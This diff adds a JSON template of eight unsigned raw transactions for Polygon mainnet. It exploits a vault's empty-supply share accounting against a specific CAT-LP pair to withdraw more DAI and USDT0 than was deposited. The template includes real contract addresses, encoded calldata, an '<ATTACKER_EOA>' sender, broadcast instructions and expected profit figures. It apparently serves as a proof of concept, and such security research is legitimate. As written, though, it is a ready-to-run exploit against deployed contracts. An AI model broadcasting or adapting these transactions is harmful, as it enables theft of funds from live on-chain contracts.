@@ -1,0 +1,127 @@
+{
+  "note": "EX-74 unsigned raw transaction template (Polygon chainId 137). No private key/signature. Replace <ATTACKER_EOA> / example 0x1111... with your EOA; regenerate steps with cast calldata. Run broadcast scripts from your own machine with PRIVATE_KEY in env only.",
+  "chainId": 137,
+  "chain": "Polygon mainnet",
+  "vault": "0x1d96B742F93CB0038ECb7Aa9643807CF2657Ce7e",
+  "catlp": "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+  "dai": "0x8f3Cf7ad23Cd3CaDbD9735AFf958023239c6A063",
+  "usdt0_dossier_USDT": "0xc2132D05D31c914a87C6611C10748AEb04B58e8F",
+  "unsigned_steps": [
+    {
+      "step": 1,
+      "stage": "deposit",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x8f3Cf7ad23Cd3CaDbD9735AFf958023239c6A063",
+      "value": "0x0",
+      "function": "transfer(address,uint256)",
+      "args": [
+        "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+        "1000000000000"
+      ],
+      "data": "0xa9059cbb0000000000000000000000008432e5c41c5c9fd2a4c0c7def017efb4f89c1327000000000000000000000000000000000000000000000000000000e8d4a51000",
+      "note": "send 1e-6 DAI (1e12 wei) to CAT-LP pair"
+    },
+    {
+      "step": 2,
+      "stage": "deposit",
+      "from": "<ATTACKER_EOA>",
+      "to": "0xc2132D05D31c914a87C6611C10748AEb04B58e8F",
+      "value": "0x0",
+      "function": "transfer(address,uint256)",
+      "args": [
+        "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+        "1000"
+      ],
+      "data": "0xa9059cbb0000000000000000000000008432e5c41c5c9fd2a4c0c7def017efb4f89c132700000000000000000000000000000000000000000000000000000000000003e8",
+      "note": "send 0.001 USDT0 (1000 units, 6dp) to CAT-LP pair"
+    },
+    {
+      "step": 3,
+      "stage": "deposit",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+      "value": "0x0",
+      "function": "mint(address)",
+      "args": [
+        "0x1111111111111111111111111111111111111111"
+      ],
+      "data": "0x6a6278420000000000000000000000001111111111111111111111111111111111111111",
+      "note": "mint CAT-LP to attacker (example address 0x1111...; replace with your address)"
+    },
+    {
+      "step": 4,
+      "stage": "deposit",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+      "value": "0x0",
+      "function": "approve(address,uint256)",
+      "args": [
+        "0x1d96B742F93CB0038ECb7Aa9643807CF2657Ce7e",
+        "1"
+      ],
+      "data": "0x095ea7b30000000000000000000000001d96b742f93cb0038ecb7aa9643807cf2657ce7e0000000000000000000000000000000000000000000000000000000000000001",
+      "note": "approve vault for 1 wei LP"
+    },
+    {
+      "step": 5,
+      "stage": "deposit",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x1d96B742F93CB0038ECb7Aa9643807CF2657Ce7e",
+      "value": "0x0",
+      "function": "deposit(uint256,uint256)",
+      "args": [
+        "1",
+        "0"
+      ],
+      "data": "0xe2bbb15800000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000000000",
+      "note": "totalSupply==0 => 1 wei share; runs in deposit block"
+    },
+    {
+      "step": 6,
+      "stage": "withdraw",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x1d96B742F93CB0038ECb7Aa9643807CF2657Ce7e",
+      "value": "0x0",
+      "function": "withdraw(uint256,uint256)",
+      "args": [
+        "1",
+        "0"
+      ],
+      "data": "0x441a3e7000000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000000000",
+      "note": "MUST be a strictly later block than step 5 (same-block guard REENTR MINT-BURN); outputs 952142695783 LP"
+    },
+    {
+      "step": 7,
+      "stage": "withdraw",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+      "value": "0x0",
+      "function": "transfer(address,uint256)",
+      "args": [
+        "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+        "952143694518"
+      ],
+      "data": "0xa9059cbb0000000000000000000000008432e5c41c5c9fd2a4c0c7def017efb4f89c1327000000000000000000000000000000000000000000000000000000ddb02fcab6",
+      "note": "dynamic: transfer full CAT-LP balance (expected 952143694518 wei = vault withdrawal + leftover minted LP less 1 wei deposited)"
+    },
+    {
+      "step": 8,
+      "stage": "withdraw",
+      "from": "<ATTACKER_EOA>",
+      "to": "0x8432E5C41C5c9Fd2A4c0c7deF017eFB4F89c1327",
+      "value": "0x0",
+      "function": "burn(address)",
+      "args": [
+        "0x1111111111111111111111111111111111111111"
+      ],
+      "data": "0x89afcb440000000000000000000000001111111111111111111111111111111111111111",
+      "note": "burn all CAT-LP to attacker: expected 953347826605652818 DAI wei + 954086 USDT0 units"
+    }
+  ],
+  "expected_net": {
+    "dai_profit_wei": "953346826605652818",
+    "usdt0_profit_units": "953086",
+    "gross_usd_at_live_prices": 1.9057104608118873,
+    "note": "see evidence/calculations.md"
+  }
+}
